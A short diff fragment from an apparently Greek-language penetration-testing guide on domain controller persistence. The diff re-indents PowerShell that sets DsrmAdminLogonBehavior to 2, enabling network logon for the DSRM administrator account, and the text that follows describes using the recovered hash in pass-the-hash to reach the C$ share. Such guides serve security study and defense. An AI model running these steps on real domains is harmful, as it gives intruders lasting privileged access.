@@ -16,9 +16,9 @@ $lsaPath = 'HKLM:\SYSTEM\CurrentControlSet\Control\Lsa'
 $current = Get-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -ErrorAction SilentlyContinue
 
 if ($null -eq $current) {
-New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
+    New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
 } else {
-Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
+    Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
 }
 ```
 Το ανακτημένο hash μπορεί στη συνέχεια να χρησιμοποιηθεί σε μια συνεδρία pass-the-hash για πρόσβαση σε πόρους όπως το administrative `C$` share. Για αυτόν τον local account, χρησιμοποιήστε το όνομα υπολογιστή του domain controller ως τιμή του `/domain`:<sup>[[3]](#references)</sup>
